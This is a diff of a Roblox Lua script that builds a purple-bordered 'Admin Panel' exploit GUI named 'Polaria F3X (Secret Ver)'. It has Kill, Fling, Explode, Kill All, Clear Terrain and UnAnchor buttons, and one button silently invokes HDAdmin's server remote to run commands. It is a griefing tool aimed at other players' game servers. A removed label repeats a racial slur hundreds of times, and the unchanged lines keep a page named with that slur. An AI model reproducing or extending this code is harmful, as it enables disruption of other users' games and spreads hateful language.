+G2L["129"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["129"]["Text"] = [[]];
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear
+G2L["12a"] = Instance.new("TextButton", G2L["128"]);
+G2L["12a"]["TextWrapped"] = true;
+G2L["12a"]["BorderSizePixel"] = 2;
+G2L["12a"]["TextSize"] = 18;
+G2L["12a"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["12a"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["12a"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["12a"]["Size"] = UDim2.new(0, 67, 0, 23);
+G2L["12a"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["12a"]["Text"] = [[Kill]];
+G2L["12a"]["Name"] = [[clear]];
+G2L["12a"]["Position"] = UDim2.new(0.67965, 0, 0.38236, 0);
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+G2L["12b"] = Instance.new("LocalScript", G2L["12a"]);
+
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear
+G2L["12c"] = Instance.new("TextButton", G2L["128"]);
+G2L["12c"]["TextWrapped"] = true;
+G2L["12c"]["BorderSizePixel"] = 2;
+G2L["12c"]["TextSize"] = 18;
+G2L["12c"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["12c"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["12c"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["12c"]["Size"] = UDim2.new(0, 67, 0, 23);
+G2L["12c"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["12c"]["Text"] = [[Fling]];
+G2L["12c"]["Name"] = [[clear]];
+G2L["12c"]["Position"] = UDim2.new(0.36489, 0, 0.38236, 0);
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+G2L["12d"] = Instance.new("LocalScript", G2L["12c"]);
+
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear
+G2L["12e"] = Instance.new("TextButton", G2L["128"]);
+G2L["12e"]["TextWrapped"] = true;
+G2L["12e"]["BorderSizePixel"] = 2;
+G2L["12e"]["TextSize"] = 18;
+G2L["12e"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["12e"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["12e"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["12e"]["Size"] = UDim2.new(0, 67, 0, 23);
+G2L["12e"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["12e"]["Text"] = [[Explode]];
+G2L["12e"]["Name"] = [[clear]];
+G2L["12e"]["Position"] = UDim2.new(0.07236, 0, 0.38236, 0);
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+G2L["12f"] = Instance.new("LocalScript", G2L["12e"]);
+
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear
+G2L["130"] = Instance.new("TextButton", G2L["128"]);
+G2L["130"]["TextWrapped"] = true;
+G2L["130"]["BorderSizePixel"] = 2;
+G2L["130"]["TextSize"] = 18;
+G2L["130"]["TextScaled"] = true;
+G2L["130"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["130"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["130"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["130"]["Size"] = UDim2.new(0, 67, 0, 23);
+G2L["130"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["130"]["Text"] = [[Hide guis]];
+G2L["130"]["Name"] = [[clear]];
+G2L["130"]["Position"] = UDim2.new(0.68068, 0, 0.6522, 0);
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+G2L["131"] = Instance.new("LocalScript", G2L["130"]);
+
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear
+G2L["132"] = Instance.new("TextButton", G2L["128"]);
+G2L["132"]["TextWrapped"] = true;
+G2L["132"]["BorderSizePixel"] = 2;
+G2L["132"]["TextSize"] = 18;
+G2L["132"]["TextScaled"] = true;
+G2L["132"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["132"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["132"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["132"]["Size"] = UDim2.new(0, 67, 0, 23);
+G2L["132"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["132"]["Text"] = [[Invis]];
+G2L["132"]["Name"] = [[clear]];
+G2L["132"]["Position"] = UDim2.new(0.36489, 0, 0.6522, 0);
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+G2L["133"] = Instance.new("LocalScript", G2L["132"]);
+
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear
+G2L["134"] = Instance.new("TextButton", G2L["128"]);
+G2L["134"]["TextWrapped"] = true;
+G2L["134"]["BorderSizePixel"] = 2;
+G2L["134"]["TextSize"] = 18;
+G2L["134"]["TextScaled"] = true;
+G2L["134"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["134"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["134"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["134"]["Size"] = UDim2.new(0, 67, 0, 23);
+G2L["134"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["134"]["Text"] = [[Vis]];
+G2L["134"]["Name"] = [[clear]];
+G2L["134"]["Position"] = UDim2.new(0.06934, 0, 0.6522, 0);
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+G2L["135"] = Instance.new("LocalScript", G2L["134"]);
+
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder
+G2L["136"] = Instance.new("Frame", G2L["11e"]);
+G2L["136"]["BorderSizePixel"] = 2;
+G2L["136"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["136"]["Size"] = UDim2.new(0, -247, 0, -143);
+G2L["136"]["Position"] = UDim2.new(1, 0, 0.99724, 0);
+G2L["136"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["136"]["Name"] = [[Holder]];
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.TextBox
+G2L["137"] = Instance.new("TextBox", G2L["136"]);
+G2L["137"]["BorderSizePixel"] = 2;
+G2L["137"]["TextWrapped"] = true;
+G2L["137"]["TextSize"] = 14;
+G2L["137"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["137"]["TextScaled"] = true;
+G2L["137"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["137"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["137"]["PlaceholderText"] = [[Pitch]];
+G2L["137"]["Size"] = UDim2.new(0, 111, 0, 20);
+G2L["137"]["Position"] = UDim2.new(0.50995, 0, 0.18159, 0);
+G2L["137"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["137"]["Text"] = [[]];
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.TextBox2
+G2L["138"] = Instance.new("TextBox", G2L["136"]);
+G2L["138"]["Name"] = [[TextBox2]];
+G2L["138"]["BorderSizePixel"] = 2;
+G2L["138"]["TextWrapped"] = true;
+G2L["138"]["TextSize"] = 14;
+G2L["138"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["138"]["TextScaled"] = true;
+G2L["138"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["138"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["138"]["PlaceholderText"] = [[Music ID]];
+G2L["138"]["Size"] = UDim2.new(0, 111, 0, 20);
+G2L["138"]["Position"] = UDim2.new(0.00826, 0, 0.18295, 0);
+G2L["138"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["138"]["Text"] = [[]];
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear
+G2L["139"] = Instance.new("TextButton", G2L["136"]);
+G2L["139"]["TextWrapped"] = true;
+G2L["139"]["BorderSizePixel"] = 2;
+G2L["139"]["TextSize"] = 18;
+G2L["139"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["139"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["139"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["139"]["Size"] = UDim2.new(0, 84, 0, 29);
+G2L["139"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["139"]["Text"] = [[Play]];
+G2L["139"]["Name"] = [[clear]];
+G2L["139"]["Position"] = UDim2.new(0.32035, 0, 0.46671, 0);
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+G2L["13a"] = Instance.new("LocalScript", G2L["139"]);
+
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.beforepage
+G2L["13b"] = Instance.new("TextButton", G2L["11e"]);
+G2L["13b"]["TextWrapped"] = true;
+G2L["13b"]["BorderSizePixel"] = 2;
+G2L["13b"]["TextSize"] = 18;
+G2L["13b"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["13b"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["13b"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["13b"]["Size"] = UDim2.new(0, 34, 0, 15);
+G2L["13b"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["13b"]["Text"] = [[<]];
+G2L["13b"]["Name"] = [[beforepage]];
+G2L["13b"]["Position"] = UDim2.new(0.45733, 0, 0.94367, 0);
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.beforepage.LocalScript
+G2L["13c"] = Instance.new("LocalScript", G2L["13b"]);
+
+
+
+-- StarterGui.po.top.Holder.brothisissecretttt.title
+G2L["13d"] = Instance.new("TextLabel", G2L["11e"]);
+G2L["13d"]["TextWrapped"] = true;
+G2L["13d"]["BorderSizePixel"] = 0;
+G2L["13d"]["TextSize"] = 19;
+G2L["13d"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["13d"]["FontFace"] = Font.new([[rbxasset://fonts/families/Nunito.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["13d"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["13d"]["BackgroundTransparency"] = 1;
+G2L["13d"]["RichText"] = true;
+G2L["13d"]["Size"] = UDim2.new(0, 87, 0, 22);
+G2L["13d"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["13d"]["Text"] = [[Admin Panel]];
+G2L["13d"]["Name"] = [[title]];
+G2L["13d"]["Position"] = UDim2.new(0.62801, 0, -0.00756, 0);
 
 
 -- StarterGui.po.top.ambientShadow
-G2L["10f"] = Instance.new("ImageLabel", G2L["2"]);
-G2L["10f"]["ZIndex"] = -15;
-G2L["10f"]["SliceCenter"] = Rect.new(10, 10, 118, 118);
-G2L["10f"]["ScaleType"] = Enum.ScaleType.Slice;
-G2L["10f"]["ImageTransparency"] = 0.81;
-G2L["10f"]["ImageColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["10f"]["AnchorPoint"] = Vector2.new(0.5, 0.5);
-G2L["10f"]["Image"] = [[rbxassetid://1316045217]];
-G2L["10f"]["Size"] = UDim2.new(1.00875, 18, 11.89655, 18);
-G2L["10f"]["BackgroundTransparency"] = 1;
-G2L["10f"]["Name"] = [[ambientShadow]];
-G2L["10f"]["Position"] = UDim2.new(0.49562, 0, 5.32759, 14);
+G2L["13e"] = Instance.new("ImageLabel", G2L["2"]);
+G2L["13e"]["ZIndex"] = -15;
+G2L["13e"]["SliceCenter"] = Rect.new(10, 10, 118, 118);
+G2L["13e"]["ScaleType"] = Enum.ScaleType.Slice;
+G2L["13e"]["ImageTransparency"] = 0.81;
+G2L["13e"]["ImageColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["13e"]["AnchorPoint"] = Vector2.new(0.5, 0.5);
+G2L["13e"]["Image"] = [[rbxassetid://1316045217]];
+G2L["13e"]["Size"] = UDim2.new(1.00875, 18, 11.89655, 18);
+G2L["13e"]["BackgroundTransparency"] = 1;
+G2L["13e"]["Name"] = [[ambientShadow]];
+G2L["13e"]["Position"] = UDim2.new(0.49562, 0, 5.32759, 14);
 
 
 -- StarterGui.po.top.penumbraShadow
-G2L["110"] = Instance.new("ImageLabel", G2L["2"]);
-G2L["110"]["ZIndex"] = -15;
-G2L["110"]["SliceCenter"] = Rect.new(10, 10, 118, 118);
-G2L["110"]["ScaleType"] = Enum.ScaleType.Slice;
-G2L["110"]["ImageTransparency"] = 0.81;
-G2L["110"]["ImageColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["110"]["AnchorPoint"] = Vector2.new(0.5, 0.5);
-G2L["110"]["Image"] = [[rbxassetid://1316045217]];
-G2L["110"]["Size"] = UDim2.new(0.99369, 18, 11.69357, 18);
-G2L["110"]["BackgroundTransparency"] = 1;
-G2L["110"]["Name"] = [[penumbraShadow]];
-G2L["110"]["Position"] = UDim2.new(0.50316, 0, 5.42908, 14);
+G2L["13f"] = Instance.new("ImageLabel", G2L["2"]);
+G2L["13f"]["ZIndex"] = -15;
+G2L["13f"]["SliceCenter"] = Rect.new(10, 10, 118, 118);
+G2L["13f"]["ScaleType"] = Enum.ScaleType.Slice;
+G2L["13f"]["ImageTransparency"] = 0.81;
+G2L["13f"]["ImageColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["13f"]["AnchorPoint"] = Vector2.new(0.5, 0.5);
+G2L["13f"]["Image"] = [[rbxassetid://1316045217]];
+G2L["13f"]["Size"] = UDim2.new(0.99369, 18, 11.69357, 18);
+G2L["13f"]["BackgroundTransparency"] = 1;
+G2L["13f"]["Name"] = [[penumbraShadow]];
+G2L["13f"]["Position"] = UDim2.new(0.50316, 0, 5.42908, 14);
 
 
 -- StarterGui.po.top.umbraShadow
-G2L["111"] = Instance.new("ImageLabel", G2L["2"]);
-G2L["111"]["ZIndex"] = -15;
-G2L["111"]["SliceCenter"] = Rect.new(10, 10, 118, 118);
-G2L["111"]["ScaleType"] = Enum.ScaleType.Slice;
-G2L["111"]["ImageTransparency"] = 0.81;
-G2L["111"]["ImageColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["111"]["AnchorPoint"] = Vector2.new(0.5, 0.5);
-G2L["111"]["Image"] = [[rbxassetid://1316045217]];
-G2L["111"]["Size"] = UDim2.new(0.99369, 18, 11.69357, 18);
-G2L["111"]["BackgroundTransparency"] = 1;
-G2L["111"]["Name"] = [[umbraShadow]];
-G2L["111"]["Position"] = UDim2.new(0.50316, 0, 5.32563, 14);
+G2L["140"] = Instance.new("ImageLabel", G2L["2"]);
+G2L["140"]["ZIndex"] = -15;
+G2L["140"]["SliceCenter"] = Rect.new(10, 10, 118, 118);
+G2L["140"]["ScaleType"] = Enum.ScaleType.Slice;
+G2L["140"]["ImageTransparency"] = 0.81;
+G2L["140"]["ImageColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["140"]["AnchorPoint"] = Vector2.new(0.5, 0.5);
+G2L["140"]["Image"] = [[rbxassetid://1316045217]];
+G2L["140"]["Size"] = UDim2.new(0.99369, 18, 11.69357, 18);
+G2L["140"]["BackgroundTransparency"] = 1;
+G2L["140"]["Name"] = [[umbraShadow]];
+G2L["140"]["Position"] = UDim2.new(0.50316, 0, 5.32563, 14);
 
 
--- StarterGui.po.troll
-G2L["112"] = Instance.new("ImageLabel", G2L["1"]);
-G2L["112"]["Active"] = true;
-G2L["112"]["BorderSizePixel"] = 0;
-G2L["112"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["112"]["Image"] = [[http://www.roblox.com/asset/?id=10693327318]];
-G2L["112"]["Size"] = UDim2.new(0, 99, 0, 99);
-G2L["112"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["112"]["BackgroundTransparency"] = 1;
-G2L["112"]["Name"] = [[troll]];
-G2L["112"]["Position"] = UDim2.new(0.851, 0, 0.875, 0);
+-- StarterGui.po.ImageLabel
+G2L["141"] = Instance.new("ImageLabel", G2L["1"]);
+G2L["141"]["ZIndex"] = 645545645;
+G2L["141"]["BorderSizePixel"] = 0;
+G2L["141"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["141"]["Image"] = [[rbxassetid://97816202139570]];
+G2L["141"]["Size"] = UDim2.new(0, 92, 0, 89);
+G2L["141"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["141"]["BackgroundTransparency"] = 1;
+G2L["141"]["Rotation"] = -49;
+G2L["141"]["Position"] = UDim2.new(0.00793, 0, 0.86003, 0);
 
 
--- StarterGui.po.troll.animate
-G2L["113"] = Instance.new("LocalScript", G2L["112"]);
-G2L["113"]["Name"] = [[animate]];
+-- StarterGui.po.ImageLabel.Rotating-GUI
+G2L["142"] = Instance.new("LocalScript", G2L["141"]);
+G2L["142"]["Name"] = [[Rotating-GUI]];
 
 
--- StarterGui.po.troll.hover
-G2L["114"] = Instance.new("LocalScript", G2L["112"]);
-G2L["114"]["Name"] = [[hover]];
+-- StarterGui.po.ImageLabel.TextLabel
+G2L["143"] = Instance.new("TextLabel", G2L["141"]);
+G2L["143"]["TextWrapped"] = true;
+G2L["143"]["TextStrokeTransparency"] = 0;
+G2L["143"]["BorderSizePixel"] = 0;
+G2L["143"]["TextSize"] = 28;
+G2L["143"]["TextScaled"] = true;
+G2L["143"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["143"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["143"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["143"]["BackgroundTransparency"] = 1;
+G2L["143"]["Size"] = UDim2.new(0, 177, 0, 26);
+G2L["143"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["143"]["Text"] = [[Polaria F3X (Secret Ver)]];
+G2L["143"]["Position"] = UDim2.new(1.13043, 0, 0, 0);
 
 
--- StarterGui.po.troll.hold
-G2L["115"] = Instance.new("Frame", G2L["112"]);
-G2L["115"]["Visible"] = false;
-G2L["115"]["BorderSizePixel"] = 2;
-G2L["115"]["BackgroundColor3"] = Color3.fromRGB(66, 66, 66);
-G2L["115"]["Size"] = UDim2.new(0, 21, 0, 10);
-G2L["115"]["Position"] = UDim2.new(0.394, 0, -0.172, 0);
-G2L["115"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["115"]["Name"] = [[hold]];
-G2L["115"]["BackgroundTransparency"] = 1;
+-- StarterGui.po.ImageLabel.TextLabel
+G2L["144"] = Instance.new("TextLabel", G2L["141"]);
+G2L["144"]["TextWrapped"] = true;
+G2L["144"]["TextStrokeTransparency"] = 0;
+G2L["144"]["BorderSizePixel"] = 0;
+G2L["144"]["TextSize"] = 28;
+G2L["144"]["TextScaled"] = true;
+G2L["144"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["144"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["144"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["144"]["BackgroundTransparency"] = 1;
+G2L["144"]["Size"] = UDim2.new(0, 177, 0, 26);
+G2L["144"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["144"]["Text"] = [[A better, nonleaked ver of polaria F3X!]];
+G2L["144"]["Position"] = UDim2.new(1.13043, 0, 0.29213, 0);
 
 
--- StarterGui.po.troll.hold.TextLabel
-G2L["116"] = Instance.new("TextLabel", G2L["115"]);
-G2L["116"]["TextWrapped"] = true;
-G2L["116"]["BorderSizePixel"] = 0;
-G2L["116"]["TextSize"] = 23;
-G2L["116"]["TextXAlignment"] = Enum.TextXAlignment.Left;
-G2L["116"]["TextScaled"] = true;
-G2L["116"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["116"]["FontFace"] = Font.new([[rbxasset://fonts/families/ComicNeueAngular.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["116"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["116"]["BackgroundTransparency"] = 1;
-G2L["116"]["Size"] = UDim2.new(0, 211, 0, 79);
-G2L["116"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["116"]["Text"] = [[nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger nigger ]];
-G2L["116"]["Position"] = UDim2.new(-0, 0, 0, 0);
+-- StarterGui.po.ImageLabel.TextLabel
+G2L["145"] = Instance.new("TextLabel", G2L["141"]);
+G2L["145"]["TextWrapped"] = true;
+G2L["145"]["TextStrokeTransparency"] = 0;
+G2L["145"]["BorderSizePixel"] = 0;
+G2L["145"]["TextSize"] = 28;
+G2L["145"]["TextScaled"] = true;
+G2L["145"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["145"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["145"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["145"]["BackgroundTransparency"] = 1;
+G2L["145"]["Size"] = UDim2.new(0, 177, 0, 26);
+G2L["145"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["145"]["Text"] = [[Made by F3XTroller67_YT]];
+G2L["145"]["Position"] = UDim2.new(1.13043, 0, 0.58427, 0);
 
 
 -- StarterGui.po.top.Drag
@@ -3026,6 +3562,7 @@ local script = G2L["d"];
 		script.Parent.Parent.scriptspage2.Visible = false
 		script.Parent.Parent.executorpage.Visible = false
 		script.Parent.Parent.outputpage.Visible = false
+		script.Parent.Parent.Parent.brothisissecretttt.Visible = false
 		script.Parent.Parent.niggerpagedestroy.Visible = false
 	end)
 end;
@@ -3041,6 +3578,7 @@ local script = G2L["f"];
 		script.Parent.Parent.executorpage.Visible = false
 		script.Parent.Parent.outputpage.Visible = false
 		script.Parent.Parent.niggerpagedestroy.Visible = false
+		script.Parent.Parent.Parent.brothisissecretttt.Visible = false
 	end)
 end;
 task.spawn(C_f);
@@ -3055,6 +3593,7 @@ local script = G2L["11"];
 		script.Parent.Parent.executorpage.Visible = false
 		script.Parent.Parent.outputpage.Visible = false
 		script.Parent.Parent.niggerpagedestroy.Visible = false
+		script.Parent.Parent.Parent.brothisissecretttt.Visible = false
 	end)
 end;
 task.spawn(C_11);
@@ -3176,8 +3715,8 @@ local script = G2L["26"];
 end;
 task.spawn(C_26);
 -- StarterGui.po.top.Holder.serverpage.UnAnchor.LocalScript
-local function C_2b()
-local script = G2L["2b"];
+local function C_2a()
+local script = G2L["2a"];
 	script.Parent.MouseButton1Click:Connect(function()
 		-- === iORB (Fixed & Clean) ===
 		-- Made by LnickyTheDestroyer (Blue2spookified version)
@@ -3336,10 +3875,10 @@ local script = G2L["2b"];
 	
 	end)
 end;
-task.spawn(C_2b);
+task.spawn(C_2a);
 -- StarterGui.po.top.Holder.serverpage.c00lkidd.LocalScript
-local function C_2d()
-local script = G2L["2d"];
+local function C_2c()
+local script = G2L["2c"];
 	script.Parent.MouseButton1Click:Connect(function()
 	local Players = game:GetService("Players")
 	local RunService = game:GetService("RunService")
@@ -3422,10 +3961,10 @@ local script = G2L["2d"];
 	
 	end)
 end;
-task.spawn(C_2d);
+task.spawn(C_2c);
 -- StarterGui.po.top.Holder.serverpage.BasePlate.LocalScript
-local function C_2f()
-local script = G2L["2f"];
+local function C_2e()
+local script = G2L["2e"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local player = game.Players.LocalPlayer
 		local char = player.Character
@@ -3723,10 +4262,10 @@ local script = G2L["2f"];
 		xd()
 	end)
 end;
-task.spawn(C_2f);
+task.spawn(C_2e);
 -- StarterGui.po.top.Holder.serverpage.Kill All.LocalScript
-local function C_31()
-local script = G2L["31"];
+local function C_30()
+local script = G2L["30"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local id = script.Parent.Parent.TextBox.Text
 		local Players = game:GetService("Players")
@@ -3824,10 +4363,10 @@ local script = G2L["31"];
 		particlescript()
 	end)
 end;
-task.spawn(C_31);
+task.spawn(C_30);
 -- StarterGui.po.top.Holder.serverpage.Clear Terrain.LocalScript
-local function C_33()
-local script = G2L["33"];
+local function C_32()
+local script = G2L["32"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local player = game.Players.LocalPlayer
 		local char = player.Character
@@ -3883,10 +4422,10 @@ local script = G2L["33"];
 		unanchorall()
 	end)
 end;
-task.spawn(C_33);
+task.spawn(C_32);
 -- StarterGui.po.top.Holder.serverpage.Disco.LocalScript
-local function C_35()
-local script = G2L["35"];
+local function C_34()
+local script = G2L["34"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
@@ -3894,10 +4433,10 @@ local script = G2L["35"];
 		RequestCommandSilent:InvokeServer(";disco")
 	end)
 end;
-task.spawn(C_35);
+task.spawn(C_34);
 -- StarterGui.po.top.Holder.serverpage.Anti.LocalScript
-local function C_37()
-local script = G2L["37"];
+local function C_36()
+local script = G2L["36"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local Players = game:GetService("Players")
 		local RunService = game:GetService("RunService")
@@ -3971,10 +4510,10 @@ local script = G2L["37"];
 		end)
 	end)
 end;
-task.spawn(C_37);
+task.spawn(C_36);
 -- StarterGui.po.top.Holder.serverpage.rain.LocalScript
-local function C_39()
-local script = G2L["39"];
+local function C_38()
+local script = G2L["38"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local Players = game:GetService("Players")
 		local RunService = game:GetService("RunService")
@@ -4076,10 +4615,10 @@ local script = G2L["39"];
 		createOrbitMesh()
 	end)
 end;
-task.spawn(C_39);
+task.spawn(C_38);
 -- StarterGui.po.top.Holder.serverpage.invis.LocalScript
-local function C_3b()
-local script = G2L["3b"];
+local function C_3a()
+local script = G2L["3a"];
 	script.Parent.MouseButton1Click:Connect(function()
 		-- made by 1sw0rd1 aka deletecar, DO NOT LEAK OR GIVE WITHOUT MY PERMISSION.
 	
@@ -4430,10 +4969,10 @@ local script = G2L["3b"];
 		spam()
 	end)
 end;
-task.spawn(C_3b);
+task.spawn(C_3a);
 -- StarterGui.po.top.Holder.serverpage.smok.LocalScript
-local function C_3d()
-local script = G2L["3d"];
+local function C_3c()
+local script = G2L["3c"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local function findBuildingTools()
 			local player = game:GetService("Players").LocalPlayer
@@ -4543,10 +5082,10 @@ local script = G2L["3d"];
